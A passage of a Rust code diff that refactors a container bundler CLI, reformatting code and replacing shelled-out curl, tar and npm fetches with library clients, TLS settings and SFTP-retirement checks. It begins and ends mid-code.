+        return Err("Missing value for --config flag".to_string());
     }
-    let instances_path_override = parsed.flag( "instances-path" ).map( PathBuf::from );
+    let config_flag_path = parsed.flag("config").map(PathBuf::from);
 
-    if parsed.has_flag( "name" ) && parsed.flag( "name" ).is_none()
-    {
-        return Err( "Missing value for --name flag".to_string() );
+    if parsed.has_flag("instances-path") && parsed.flag("instances-path").is_none() {
+        return Err("Missing value for --instances-path flag".to_string());
+    }
+    let instances_path_override = parsed.flag("instances-path").map(PathBuf::from);
+
+    if parsed.has_flag("name") && parsed.flag("name").is_none() {
+        return Err("Missing value for --name flag".to_string());
     }
     let name_override = parsed
-        .flag( "name" )
-        .or_else( || parsed.flag( "instance-name" ) )
-        .map( |s| s.to_string() );
+        .flag("name")
+        .or_else(|| parsed.flag("instance-name"))
+        .map(|s| s.to_string());
 
-    if name_override.is_none()
-    {
-        return Err( "Error: --name is a mandatory argument. Please specify a name for this pod instance.".to_string() );
+    if name_override.is_none() {
+        return Err(
+            "Error: --name is a mandatory argument. Please specify a name for this pod instance."
+                .to_string(),
+        );
     }
 
-    if parsed.has_flag( "id" ) && parsed.flag( "id" ).is_none()
-    {
-        return Err( "Missing value for --id flag".to_string() );
+    if parsed.has_flag("id") && parsed.flag("id").is_none() {
+        return Err("Missing value for --id flag".to_string());
     }
-    let id_override = parsed.flag( "id" ).map( |s| s.to_string() );
+    let id_override = parsed.flag("id").map(|s| s.to_string());
 
-    if parsed.has_flag( "image-name" ) && parsed.flag( "image-name" ).is_none()
-    {
-        return Err( "Missing value for --image-name flag".to_string() );
+    if parsed.has_flag("image-name") && parsed.flag("image-name").is_none() {
+        return Err("Missing value for --image-name flag".to_string());
     }
-    let image_name_override = parsed.flag( "image-name" ).map( |s| s.to_string() );
+    let image_name_override = parsed.flag("image-name").map(|s| s.to_string());
 
-    let aether_config = load_aether_config();
-
-    let source = match parsed.positional( 0 ) {
-        Some( "bundle" ) => parsed.positional( 1 ).unwrap_or( "." ),
-        Some( s ) => s,
-        None => ".",
+    let aether_config = match rt_opts.config_override {
+        Some(ref cfg) => Some(cfg.clone()),
+        None => load_aether_config(config_flag_path.as_deref())?,
     };
 
-    let target_dir;
-
-    if( source.starts_with( "/" ) || source.starts_with( "./" ) || source.starts_with( "../" ) || source == "." )
-    {
-        target_dir = PathBuf::from( source );
-    }
-    else
-    {
-        let unique_id = std::time::SystemTime::now()
-            .duration_since( std::time::UNIX_EPOCH )
-            .unwrap_or_default()
-            .as_nanos();
-
-        let tmp_path = std::env::temp_dir().join( format!( "aether-build-{}", unique_id ));
-
-        if( fs::create_dir_all( &tmp_path ).is_err() )
-        {
-            return Err( "Failed to create temporary build directory".to_string() );
-        }
-
-        *temp_dir_to_clean = Some( tmp_path.clone() );
-
-        if( source.ends_with( ".git" ))
-        {
-            println!( "Cloning git repository: {}...", source );
-
-            let status = Command::new( "git" )
-                .arg( "clone" )
-                .arg( source )
-                .arg( &tmp_path )
-                .status();
-
-            if( status.map( |s| !s.success() ).unwrap_or( true ))
-            {
-                return Err( "Failed to clone git repository".to_string() );
+    // Validate upload target upfront so retired SFTP targets or missing config fail fast!
+    let resolved_upload_target: Option<(String, StorageTarget)> =
+        if let Some(ref target_name) = upload_target {
+            reject_sftp_upload_arg(target_name)?;
+            let config = aether_config.as_ref().ok_or_else(|| {
+                "No .aether configuration file located. Cannot upload.".to_string()
+            })?;
+            if config.storage.is_empty() {
+                return Err("No 'storage' targets defined in .aether config file.".to_string());
             }
-
-            target_dir = tmp_path;
-        }
-        else if( source.ends_with( ".tar.gz" ) || source.ends_with( ".tgz" ) || source.ends_with( ".zip" ))
-        {
-            println!( "Downloading remote archive: {}...", source );
-
-            let archive_name = if( source.ends_with( ".zip" )){ "archive.zip" } else { "archive.tgz" };
-            let archive_path = tmp_path.join( archive_name );
-
-            let status = Command::new( "curl" )
-                .arg( "-L" )
-                .arg( source )
-                .arg( "-o" )
-                .arg( &archive_path )
-                .status();
-
-            if( status.map( |s| !s.success() ).unwrap_or( true ))
-            {
-                return Err( "Failed to download remote archive".to_string() );
-            }
-
-            if( source.ends_with( ".zip" ))
-            {
-                let unzip_status = Command::new( "unzip" )
-                    .arg( &archive_path )
-                    .arg( "-d" )
-                    .arg( &tmp_path )
-                    .status();
-
-                if( unzip_status.map( |s| !s.success() ).unwrap_or( true ))
-                {
-                    return Err( "Failed to extract zip archive".to_string() );
-                }
-            }
-            else
-            {
-                let tar_status = Command::new( "tar" )
-                    .arg( "-xzf" )
-                    .arg( &archive_path )
-                    .arg( "-C" )
-                    .arg( &tmp_path )
-                    .status();
-
-                if( tar_status.map( |s| !s.success() ).unwrap_or( true ))
-                {
-                    return Err( "Failed to extract tar archive".to_string() );
-                }
-            }
-
-            let _ = fs::remove_file( &archive_path );
-
-            target_dir = match( find_package_json_dir( &tmp_path ))
-            {
-                Some( d ) => d,
-                None => {
-                    return Err( "Could not locate package.json in downloaded archive".to_string() );
-                }
-            };
-        }
-        else
-        {
-            let mut npm_target_registry = None;
-            let mut npm_scope = "default".to_string();
-
-            if let Some( ref config ) = aether_config
-                && let Some( ref npm_config ) = config.npm
-                    && let (Some(registries), Some(orgs)) = (&npm_config.registries, &npm_config.organizations)
-                    {
-                        if( source.starts_with( '@' ))
-                            && let Some( slash ) = source.find( '/' )
-                            {
-                                npm_scope = source[..slash].to_string();
-                            }
-
-                        let lookup_key = npm_scope.strip_prefix('@').unwrap_or( &npm_scope );
-                        let registry_name = orgs.get( lookup_key ).or_else( || orgs.get( "default" ));
-                        if let Some( reg_name ) = registry_name
-                        {
-                            npm_target_registry = registries.get( reg_name ).cloned();
-                        }
-                    }
-
-            if let Some( ref reg ) = npm_target_registry
-            {
-                let npmrc_content = generate_npmrc_content( &npm_scope, reg );
-                let npmrc_path = tmp_path.join( ".npmrc" );
-                println!( "Injecting temporary auth settings into .npmrc for scope: {}...", npm_scope );
-
-                if( fs::write( &npmrc_path, npmrc_content ).is_err() )
-                {
-                    println!( "Warning: Failed to write temporary .npmrc file." );
-                }
-            }
-
-            println!( "Fetching NPM package: {}...", source );
-
-            let pack_status = Command::new( "npm" )
-                .arg( "pack" )
-                .arg( source )
-                .current_dir( &tmp_path )
-                .status();
-
-            if( pack_status.map( |s| !s.success() ).unwrap_or( true ))
-            {
-                return Err( "Failed to download npm package".to_string() );
-            }
-
-            let mut tgz_path = None;
-
-            if let Ok( entries ) = fs::read_dir( &tmp_path )
-            {
-                for entry in entries.flatten()
-                {
-                    let path = entry.path();
-
-                    if( path.is_file() && path.extension().map( |e| e == "tgz" ).unwrap_or( false ))
-                    {
-                        tgz_path = Some( path );
-
-                        break;
-                    }
-                }
-            }
-
-            if( tgz_path.is_none() )
-            {
-                return Err( "Failed to locate packed npm archive".to_string() );
-            }
-
-            let archive_path = tgz_path.unwrap();
-
-            let tar_status = Command::new( "tar" )
-                .arg( "-xzf" )
-                .arg( &archive_path )
-                .arg( "-C" )
-                .arg( &tmp_path )
-                .status();
-
-            if( tar_status.map( |s| !s.success() ).unwrap_or( true ))
-            {
-                return Err( "Failed to extract npm package archive".to_string() );
-            }
-
-            let _ = fs::remove_file( &archive_path );
-
-            let package_dir = tmp_path.join( "package" );
-
-            target_dir = if( package_dir.exists() ){ package_dir } else { tmp_path };
-        }
-    }
-
-    if( !target_dir.exists() )
-    {
-        return Err( format!( "Target directory \"{}\" does not exist", target_dir.display() ));
-    }
-
-    let yaml_yaml = target_dir.join( "aether.yaml" );
-    let yaml_yml = target_dir.join( "aether.yml" );
-    let pkg_path = target_dir.join( "package.json" );
-
-    let (project_name, project_version, container_cfg, pkg_opt) = if yaml_yaml.exists() || yaml_yml.exists() {
-        let ypath = if yaml_yaml.exists() { yaml_yaml.clone() } else { yaml_yml.clone() };
-        println!( "\x1b[34mReading configuration from: {}...\x1b[0m", ypath.display() );
-        let content = fs::read_to_string( &ypath ).map_err( |e| format!( "Error reading {}: {}", ypath.display(), e ) )?;
-        let parsed: ConfigValue = aether_common::system::yaml::from_yaml_str( &content ).map_err( |e| format!( "Error parsing {}: {}", ypath.display(), e ) )?;
-
-        let dir_name = target_dir.file_name().map( |n| n.to_string_lossy().to_string() ).unwrap_or_else( || "unknown".to_string() );
-        let name = parsed.get("name").and_then(|v| v.as_str()).map(|s| s.to_string()).or_else(|| parsed.get("id").and_then(|v| v.as_str()).map(|s| s.to_string())).unwrap_or(dir_name);
-        let version = parsed.get("version").and_then(|v| v.as_str()).unwrap_or("1.0.0").to_string();
-
-        let cfg = parse_container_config_from_manifest( &parsed, &ypath.display().to_string() )?;
-
-        let pkg = if pkg_path.exists() {
-            fs::read_to_string(&pkg_path).ok().and_then(|c| webergency_stack_core::codec::json::from_str::<PackageJson>(&c).ok())
+            let target = config.storage.get(target_name).ok_or_else(|| {
+                format!(
+                    "Storage target '{}' is not defined in .aether config file.",
+                    target_name
+                )
+            })?;
+            validate_storage_target_supported(target_name, target)?;
+            Some((target_name.clone(), target.clone()))
         } else {
             None
         };
 
-        (name, version, Some(cfg), pkg)
-    } else if pkg_path.exists() {
-        println!( "\x1b[34mReading configuration from: {}...\x1b[0m", pkg_path.display() );
-        let content = fs::read_to_string( &pkg_path ).map_err( |e| format!( "Error reading package.json: {}", e ) )?;
-        let pkg: PackageJson = webergency_stack_core::codec::json::from_str( &content ).map_err( |e| format!( "Error parsing package.json: {}", e ) )?;
-        let dir_name = target_dir.file_name().map( |n| n.to_string_lossy().to_string() ).unwrap_or_else( || "unknown".to_string() );
-        let name = pkg.name.clone().unwrap_or(dir_name);
-        let version = pkg.version.clone().unwrap_or_else(|| "1.0.0".to_string());
-        let container = pkg.container.clone();
-        (name, version, container, Some(pkg))
-    } else {
-        return Err( format!( "Neither aether.yaml nor package.json found in \"{}\"", target_dir.display() ));
+    let source = match parsed.positional(0) {
+        Some("bundle") => parsed.positional(1).unwrap_or("."),
+        Some(s) => s,
+        None => ".",
     };
 
-    let runtime = container_cfg.as_ref().and_then( |c| c.runtime.clone() );
-
-    let runtime_str = if let Some( rt ) = runtime
-    {
-        println!( "\x1b[33mRuntime specified:\x1b[0m {}", rt.to_uppercase() );
-        rt
+    if source.trim().to_ascii_lowercase().starts_with("sftp://") {
+        return Err(sftp_retirement_error(source));
     }
-    else
+
+    let tls_cfg = rt_opts.effective_tls_config()?;
+    let target_dir;
+
+    if source.starts_with('/')
+        || source.starts_with("./")
+        || source.starts_with("../")
+        || source == "."
     {
-        let detected = if( target_dir.join( "bun.lockb" ).exists() || target_dir.join( "bun.lock" ).exists() )
-        {
-            "bun".to_string()
+        target_dir = PathBuf::from(source);
+    } else {
+        let unique_id = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap_or_default()
+            .as_nanos();
+
+        let tmp_path =
+            std::env::temp_dir().join(format!("aether-build-{}-{}", std::process::id(), unique_id));
+
+        if fs::create_dir_all(&tmp_path).is_err() {
+            return Err("Failed to create temporary build directory".to_string());
         }
-        else if( target_dir.join( "deno.json" ).exists() || target_dir.join( "import_map.json" ).exists() )
-        {
-            "deno".to_string()
+
+        *temp_dir_to_clean = Some(tmp_path.clone());
+
+        if source.ends_with(".git") {
+            println!("Cloning git repository: {}...", source);
+
+            let status = Command::new("git")
+                .arg("clone")
+                .arg(source)
+                .arg(&tmp_path)
+                .status();
+
+            if status.map(|s| !s.success()).unwrap_or(true) {
+                return Err("Failed to clone git repository".to_string());
+            }
+
+            target_dir = tmp_path;
+        } else if let Some(archive_kind) = detect_remote_archive_kind(source) {
+            println!("Downloading remote archive: {}...", source);
+
+            let unwrapped = download_and_extract_remote_archive(
+                source,
+                archive_kind,
+                &tmp_path,
+                tls_cfg.clone(),
+            )?;
+
+            target_dir = find_package_json_dir(&unwrapped).ok_or_else(|| {
+                "Could not locate aether.yaml or package.json in downloaded archive".to_string()
+            })?;
+        } else {
+            println!("Fetching NPM package: {}...", source);
+
+            let default_npm = aether_common::system::NpmConfig::default();
+            let npm_cfg = aether_config
+                .as_ref()
+                .map(|c| &c.npm)
+                .unwrap_or(&default_npm);
+            let mut npm_client =
+                NpmClient::from_config(npm_cfg).with_env_token_fallback(rt_opts.use_env_npm_token);
+            if let Some(ref tls) = tls_cfg {
+                npm_client = npm_client.with_tls_config(tls.clone());
+            }
+
+            let pkg_extract_dir = tmp_path.join("package");
+            npm_client.fetch_and_extract_package(source, &pkg_extract_dir)?;
+            target_dir = pkg_extract_dir;
         }
-        else
-        {
-            "node".to_string()
+    }
+
+    if !target_dir.exists() {
+        return Err(format!(
+            "Target directory \"{}\" does not exist",
+            target_dir.display()
+        ));
+    }
+
+    let yaml_yaml = target_dir.join("aether.yaml");
+    let yaml_yml = target_dir.join("aether.yml");
+    let pkg_path = target_dir.join("package.json");
+
+    let (project_name, project_version, container_cfg, pkg_opt) =
+        if yaml_yaml.exists() || yaml_yml.exists() {
+            let ypath = if yaml_yaml.exists() {
+                yaml_yaml.clone()
+            } else {
+                yaml_yml.clone()
+            };
+            println!(
+                "\x1b[34mReading configuration from: {}...\x1b[0m",
+                ypath.display()
+            );
+            let content = fs::read_to_string(&ypath)
+                .map_err(|e| format!("Error reading {}: {}", ypath.display(), e))?;
+            let parsed: ConfigValue = aether_common::system::yaml::from_yaml_str(&content)
+                .map_err(|e| format!("Error parsing {}: {}", ypath.display(), e))?;
+
+            let dir_name = target_dir
+                .file_name()
+                .map(|n| n.to_string_lossy().to_string())
+                .unwrap_or_else(|| "unknown".to_string());
+            let name = parsed
+                .get("name")
+                .and_then(|v| v.as_str())
+                .map(|s| s.to_string())
+                .or_else(|| {
+                    parsed
+                        .get("id")
+                        .and_then(|v| v.as_str())
+                        .map(|s| s.to_string())
+                })
+                .unwrap_or(dir_name);
+            let version = parsed
+                .get("version")
+                .and_then(|v| v.as_str())
+                .unwrap_or("1.0.0")
+                .to_string();
+
+            let cfg = parse_container_config_from_manifest(&parsed, &ypath.display().to_string())?;
+
+            let pkg = if pkg_path.exists() {
+                fs::read_to_string(&pkg_path).ok().and_then(|c| {
+                    webergency_stack_core::codec::json::from_str::<PackageJson>(&c).ok()
+                })
+            } else {
+                None
+            };
+
+            (name, version, Some(cfg), pkg)
+        } else if pkg_path.exists() {
+            println!(
+                "\x1b[34mReading configuration from: {}...\x1b[0m",
+                pkg_path.display()
+            );
+            let content = fs::read_to_string(&pkg_path)
+                .map_err(|e| format!("Error reading package.json: {}", e))?;
+            let pkg: PackageJson = webergency_stack_core::codec::json::from_str(&content)
+                .map_err(|e| format!("Error parsing package.json: {}", e))?;
+            let dir_name = target_dir
+                .file_name()
+                .map(|n| n.to_string_lossy().to_string())
+                .unwrap_or_else(|| "unknown".to_string());
+            let name = pkg.name.clone().unwrap_or(dir_name);
+            let version = pkg.version.clone().unwrap_or_else(|| "1.0.0".to_string());
+            let container = pkg.container.clone();
+            (name, version, container, Some(pkg))
+        } else {
+            return Err(format!(
+                "Neither aether.yaml nor package.json found in \"{}\"",
+                target_dir.display()
+            ));
         };
 
-        println!( "\x1b[33mAuto-detected runtime:\x1b[0m {}", detected.to_uppercase() );
+    let runtime = container_cfg.as_ref().and_then(|c| c.runtime.clone());
+
+    let runtime_str = if let Some(rt) = runtime {
+        println!("\x1b[33mRuntime specified:\x1b[0m {}", rt.to_uppercase());
+        rt
+    } else {
+        let detected =
+            if target_dir.join("bun.lockb").exists() || target_dir.join("bun.lock").exists() {
+                "bun".to_string()
+            } else if target_dir.join("deno.json").exists()
+                || target_dir.join("import_map.json").exists()
+            {
+                "deno".to_string()
+            } else {
+                "node".to_string()
+            };
+
+        println!(
+            "\x1b[33mAuto-detected runtime:\x1b[0m {}",
+            detected.to_uppercase()
+        );
         detected
     };
-    let main_file = pkg_opt.as_ref().and_then( |p| p.main.clone() ).unwrap_or_else( || "index.js".to_string() );
+    let main_file = pkg_opt
+        .as_ref()
+        .and_then(|p| p.main.clone())
+        .unwrap_or_else(|| "index.js".to_string());
 
     let pkg_name = project_name.clone();
     let pkg_version = project_version.clone();
-    let build_dir = container_cfg.as_ref().and_then(|c| c.web_build_dir.clone()).unwrap_or_else(|| "dist".to_string());
-    let has_build_script = pkg_opt.as_ref().and_then( |p| p.scripts.as_ref() ).map( |s| s.contains_key( "build" ) ).unwrap_or( false );
+    let build_dir = container_cfg
+        .as_ref()
+        .and_then(|c| c.web_build_dir.clone())
+        .unwrap_or_else(|| "dist".to_string());
+    let has_build_script = pkg_opt
+        .as_ref()
+        .and_then(|p| p.scripts.as_ref())
+        .map(|s| s.contains_key("build"))
+        .unwrap_or(false);
     let is_bun = target_dir.join("bun.lockb").exists() || target_dir.join("bun.lock").exists();
 
     let (default_command, dockerfile_content) = build_dockerfile_and_default_command(
@@ -909,114 +1016,123 @@ fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Re
 
     let allowed_domains = container_cfg
         .as_ref()
-        .and_then( |c| c.allowed_domains.clone().or_else( || c.domains.clone() ))
+        .and_then(|c| c.allowed_domains.clone().or_else(|| c.domains.clone()))
         .unwrap_or_default();
 
     let allowed_ips = container_cfg
         .as_ref()
-        .and_then( |c| c.allowed_ips.clone().or_else( || c.ips.clone() ))
+        .and_then(|c| c.allowed_ips.clone().or_else(|| c.ips.clone()))
         .unwrap_or_default();
 
     let ports = container_cfg
         .as_ref()
-        .and_then( |c| c.ports.clone() )
+        .and_then(|c| c.ports.clone())
         .unwrap_or_default();
 
-    let vpn = container_cfg
-        .as_ref()
-        .and_then( |c| c.vpn.as_ref().map( |v| {
-            let interface = v.interface.clone().unwrap_or_else( || "wg0".to_string() );
-            let allowed_ips = v.allowed_ips.clone().or_else( || v.ips.clone() ).unwrap_or_default();
+    let vpn = container_cfg.as_ref().and_then(|c| {
+        c.vpn.as_ref().map(|v| {
+            let interface = v.interface.clone().unwrap_or_else(|| "wg0".to_string());
+            let allowed_ips = v
+                .allowed_ips
+                .clone()
+                .or_else(|| v.ips.clone())
+                .unwrap_or_default();
             VpnSandboxConfig {
                 interface,
                 allowed_ips,
             }
-        }));
+        })
+    });
 
     let image = if let Some(ref img) = image_name_override {
         img.clone()
     } else {
         container_cfg
             .as_ref()
-            .and_then( |c| c.image.clone() )
-            .unwrap_or_else( || format!( "aether-{}:latest", project_name ))
+            .and_then(|c| c.image.clone())
+            .unwrap_or_else(|| format!("aether-{}:latest", project_name))
     };
 
     let command_val = container_cfg
         .as_ref()
-        .and_then( |c| c.command.clone().or_else( || c.entrypoint.clone() ));
+        .and_then(|c| c.command.clone().or_else(|| c.entrypoint.clone()));
 
-    let command = match( command_val )
-    {
-        Some( ConfigValue::Array( arr )) => {
-            arr.iter().map( |v| v.as_str().unwrap_or( "" ).to_string() ).collect()
-        }
-        Some( ConfigValue::String( s )) => {
-            s.split_whitespace().map( |part| part.to_string() ).collect()
-        }
-        _ => default_command
+    let command = match command_val {
+        Some(ConfigValue::Array(arr)) => arr
+            .iter()
+            .map(|v| v.as_str().unwrap_or("").to_string())
+            .collect(),
+        Some(ConfigValue::String(s)) => s.split_whitespace().map(|part| part.to_string()).collect(),
+        _ => default_command,
     };
 
-    let mut instance_name = name_override.unwrap_or_else( || project_name.clone() );
-    instance_name = instance_name.replace("/", "-");
+    let mut instance_name = name_override.unwrap_or_else(|| project_name.clone());
+    instance_name = instance_name.replace('/', "-");
 
-    let instance_id = id_override.unwrap_or_else( aether_common::system::generate_instance_id );
-    aether_common::system::validate_safe_identifier( &instance_id )?;
+    let instance_id = id_override.unwrap_or_else(aether_common::system::generate_instance_id);
+    aether_common::system::validate_safe_identifier(&instance_id)?;
 
     let instances_dir = if let Some(ref path) = instances_path_override {
-        path.join( &instance_id )
+        path.join(&instance_id)
     } else {
-        match( find_instances_dir() )
-        {
-            Some( dir ) => dir.join( &instance_id ),
+        match find_instances_dir() {
+            Some(dir) => dir.join(&instance_id),
             None => {
                 let mut d = target_dir.clone();
                 d.pop();
                 d.pop();
-                d.push( "instances" );
-                d.push( &instance_id );
+                d.push("instances");
+                d.push(&instance_id);
                 d
             }
         }
     };
 
-    println!( "\x1b[34mOutput instance folder: {}...\x1b[0m", instances_dir.display() );
+    println!(
+        "\x1b[34mOutput instance folder: {}...\x1b[0m",
+        instances_dir.display()
+    );
 
-    if( !instances_dir.exists() )
-    {
-        let _ = fs::create_dir_all( &instances_dir );
+    if !instances_dir.exists() {
+        let _ = fs::create_dir_all(&instances_dir);
     }
 
-    let storage_dir = instances_dir.join( "storage" );
+    let storage_dir = instances_dir.join("storage");
     if !storage_dir.exists() {
-        let _ = fs::create_dir_all( &storage_dir );
+        let _ = fs::create_dir_all(&storage_dir);
     }
 
-    let dest_env_enc = instances_dir.join( ".env.enc" );
+    let dest_env_enc = instances_dir.join(".env.enc");
     if !dest_env_enc.exists() {
-        let src_template = target_dir.join( ".env.template" );
-        let src_example = target_dir.join( ".env.example" );
+        let src_template = target_dir.join(".env.template");
+        let src_example = target_dir.join(".env.example");
         let raw_content = if src_example.exists() {
-            println!( "\x1b[32mPopulating encrypted secrets from example: {}...\x1b[0m", src_example.display() );
-            fs::read_to_string( &src_example ).unwrap_or_default()
+            println!(
+                "\x1b[32mPopulating encrypted secrets from example: {}...\x1b[0m",
+                src_example.display()
+            );
+            fs::read_to_string(&src_example).unwrap_or_default()
         } else if src_template.exists() {
-            println!( "\x1b[32mPopulating encrypted secrets from template: {}...\x1b[0m", src_template.display() );
-            fs::read_to_string( &src_template ).unwrap_or_default()
+            println!(
+                "\x1b[32mPopulating encrypted secrets from template: {}...\x1b[0m",
+                src_template.display()
+            );
+            fs::read_to_string(&src_template).unwrap_or_default()
         } else {
-            println!( "\x1b[32mInitializing empty encrypted secrets file...\x1b[0m" );
+            println!("\x1b[32mInitializing empty encrypted secrets file...\x1b[0m");
             String::new()
         };
-        let vars = aether_common::system::crypto::parse_env_str( &raw_content );
-        let _ = aether_common::system::crypto::save_env_to_dir( &instances_dir, &vars );
+        let vars = aether_common::system::crypto::parse_env_str(&raw_content);
+        let _ = aether_common::system::crypto::save_env_to_dir(&instances_dir, &vars);
     }
 
-    let dest_example = instances_dir.join( ".env.example" );
-    let src_example = target_dir.join( ".env.example" );
-    let src_template = target_dir.join( ".env.template" );
+    let dest_example = instances_dir.join(".env.example");
+    let src_example = target_dir.join(".env.example");
+    let src_template = target_dir.join(".env.template");
     if src_example.exists() {
-        let _ = fs::copy( &src_example, &dest_example );
+        let _ = fs::copy(&src_example, &dest_example);
     } else if src_template.exists() {
-        let _ = fs::copy( &src_template, &dest_example );
+        let _ = fs::copy(&src_template, &dest_example);
     }
 
     let dest_yaml1 = instances_dir.join("aether.yaml");
@@ -1036,37 +1152,31 @@ fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Re
         let _ = fs::copy(&src_pkg, &dest_pkg);
     }
 
-    let dest_aether_docker = instances_dir.join( "aether.docker" );
-    let src_aether_docker = target_dir.join( "aether.docker" );
-
-    if( src_aether_docker.exists() )
-    {
-        let _ = fs::copy( &src_aether_docker, &dest_aether_docker );
+    let dest_aether_docker = instances_dir.join("aether.docker");
+    let src_aether_docker = target_dir.join("aether.docker");
+    if src_aether_docker.exists() {
+        let _ = fs::copy(&src_aether_docker, &dest_aether_docker);
     }
 
-    let dockerfile_path = resolve_dockerfile_path( &target_dir );
-    let using_aether_docker = dockerfile_path.file_name()
-        .and_then( |n| n.to_str() )
-        .map( |n| n == "aether.docker" )
-        .unwrap_or( false );
+    let dockerfile_path = resolve_dockerfile_path(&target_dir);
+    let using_aether_docker = dockerfile_path
+        .file_name()
+        .and_then(|n| n.to_str())
+        .map(|n| n == "aether.docker")
+        .unwrap_or(false);
 
-    if( !no_build )
-    {
-        if( using_aether_docker )
-        {
-            println!( "\x1b[90mUsing package aether.docker (custom image definition).\x1b[0m" );
-        }
-        else if( dockerfile_path.exists() && !overwrite )
-        {
-            println!( "\x1b[90mDockerfile already exists. Skipping creation. Use --overwrite to replace.\x1b[0m" );
-        }
-        else
-        {
-            println!( "\x1b[32mGenerating Dockerfile...\x1b[0m" );
+    if !no_build {
+        if using_aether_docker {
+            println!("\x1b[90mUsing package aether.docker (custom image definition).\x1b[0m");
+        } else if dockerfile_path.exists() && !overwrite {
+            println!(
+                "\x1b[90mDockerfile already exists. Skipping creation. Use --overwrite to replace.\x1b[0m"
+            );
+        } else {
+            println!("\x1b[32mGenerating Dockerfile...\x1b[0m");
 
-            if( fs::write( &dockerfile_path, dockerfile_content ).is_err() )
-            {
-                return Err( "Error writing Dockerfile".to_string() );
+            if fs::write(&dockerfile_path, dockerfile_content).is_err() {
+                return Err("Error writing Dockerfile".to_string());
             }
         }
     }
@@ -1084,7 +1194,8 @@ fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Re
 
     let mut registry: ConfigValue = if registry_path.exists() {
         match fs::read_to_string(&registry_path) {
-            Ok(content) => webergency_stack_core::codec::json::from_str(&content).unwrap_or_else(|_| webergency_stack_core::json!({})),
+            Ok(content) => webergency_stack_core::codec::json::from_str(&content)
+                .unwrap_or_else(|_| webergency_stack_core::json!({})),
             Err(_) => webergency_stack_core::json!({}),
         }
     } else {
@@ -1095,7 +1206,8 @@ fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Re
         registry = webergency_stack_core::json!({});
     }
 
-    let existing_sandbox_id = registry.get(&instance_id)
+    let existing_sandbox_id = registry
+        .get(&instance_id)
         .and_then(|entry| entry.get("sandbox"))
         .and_then(|sb| sb.get("id"))
         .and_then(|id| id.as_u64())
@@ -1126,375 +1238,282 @@ fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Re
             },
             "sandbox": sandbox_json,
         });
-        registry.as_object_mut().unwrap().insert(instance_id.clone(), new_entry);
+        registry
+            .as_object_mut()
+            .unwrap()
+            .insert(instance_id.clone(), new_entry);
     }
 
     let registry_content = webergency_stack_core::codec::json::to_string_pretty(&registry);
     let _ = fs::write(&registry_path, registry_content);
 
-    println!( "\x1b[34mBuilding container image: {}...\x1b[0m", image );
+    println!("\x1b[34mBuilding container image: {}...\x1b[0m", image);
 
     let mut build_tool = String::new();
 
-    if( !no_build )
-    {
-        if( Command::new( "podman" ).arg( "--version" ).stdout( Stdio::null() ).stderr( Stdio::null() ).output().is_ok() )
+    if !no_build {
+        if Command::new("podman")
+            .arg("--version")
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .output()
+            .is_ok()
         {
             build_tool = "podman".to_string();
-        }
-        else if( Command::new( "docker" ).arg( "--version" ).stdout( Stdio::null() ).stderr( Stdio::null() ).output().is_ok() )
+        } else if Command::new("docker")
+            .arg("--version")
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .output()
+            .is_ok()
         {
             build_tool = "docker".to_string();
         }
     }
 
-    if( build_tool.is_empty() )
-    {
-        if( no_build )
-        {
-            println!( "\x1b[33mBypassing local container image compilation (--no-build active).\x1b[0m" );
+    if build_tool.is_empty() {
+        if no_build {
+            println!(
+                "\x1b[33mBypassing local container image compilation (--no-build active).\x1b[0m"
+            );
+        } else {
+            println!(
+                "\x1b[33mWarning: Neither podman nor docker commands could be located on host machine.\x1b[0m"
+            );
+            println!("Please build the container manually using:");
+            println!(
+                "  podman build -f {} -t {} {}",
+                dockerfile_path.display(),
+                image,
+                target_dir.display()
+            );
         }
-        else
-        {
-            println!( "\x1b[33mWarning: Neither podman nor docker commands could be located on host machine.\x1b[0m" );
-            println!( "Please build the container manually using:" );
-            println!( "  podman build -f {} -t {} {}", dockerfile_path.display(), image, target_dir.display() );
-        }
-    }
-    else
-    {
-        let mut build_cmd = Command::new( &build_tool );
-        build_cmd.arg( "build" );
+    } else {
+        let mut build_cmd = Command::new(&build_tool);
+        build_cmd.arg("build");
 
-        if( build_tool == "podman" )
-        {
-            build_cmd.arg( "--pull=newer" );
-        }
-        else if( build_tool == "docker" )
-        {
-            build_cmd.arg( "--pull" );
+        if build_tool == "podman" {
+            build_cmd.arg("--pull=newer");
+        } else if build_tool == "docker" {
+            build_cmd.arg("--pull");
         }
 
         build_cmd
-            .arg( "-f" )
-            .arg( &dockerfile_path )
-            .arg( "-t" )
-            .arg( &image )
-            .arg( "." )
-            .current_dir( &target_dir );
+            .arg("-f")
+            .arg(&dockerfile_path)
+            .arg("-t")
+            .arg(&image)
+            .arg(".")
+            .current_dir(&target_dir);
 
-        let pull_flag = if build_tool == "podman" { "--pull=newer " } else { "--pull " };
-        println!( "Executing: \x1b[90m{} build {}-f \"{}\" -t {} .\x1b[0m in {}", build_tool, pull_flag, dockerfile_path.display(), image, target_dir.display() );
+        let pull_flag = if build_tool == "podman" {
+            "--pull=newer "
+        } else {
+            "--pull "
+        };
+        println!(
+            "Executing: \x1b[90m{} build {}-f \"{}\" -t {} .\x1b[0m in {}",
+            build_tool,
+            pull_flag,
+            dockerfile_path.display(),
+            image,
+            target_dir.display()
+        );
 
-        build_cmd.stdout( Stdio::piped() );
-        build_cmd.stderr( Stdio::piped() );
+        build_cmd.stdout(Stdio::piped());
+        build_cmd.stderr(Stdio::piped());
 
         let output = build_cmd.output();
-        let log_path = target_dir.join( "build.log" );
+        let log_path = target_dir.join("build.log");
 
-        match output
-        {
-            Ok( out ) => {
-                let stdout_str = String::from_utf8_lossy( &out.stdout ).to_string();
-                let stderr_str = String::from_utf8_lossy( &out.stderr ).to_string();
+        match output {
+            Ok(out) => {
+                let stdout_str = String::from_utf8_lossy(&out.stdout).to_string();
+                let stderr_str = String::from_utf8_lossy(&out.stderr).to_string();
 
-                let combined = format!( "=== STDOUT ===\n{}\n=== STDERR ===\n{}\n", stdout_str, stderr_str );
-                let _ = fs::write( &log_path, combined );
+                let combined = format!(
+                    "=== STDOUT ===\n{}\n=== STDERR ===\n{}\n",
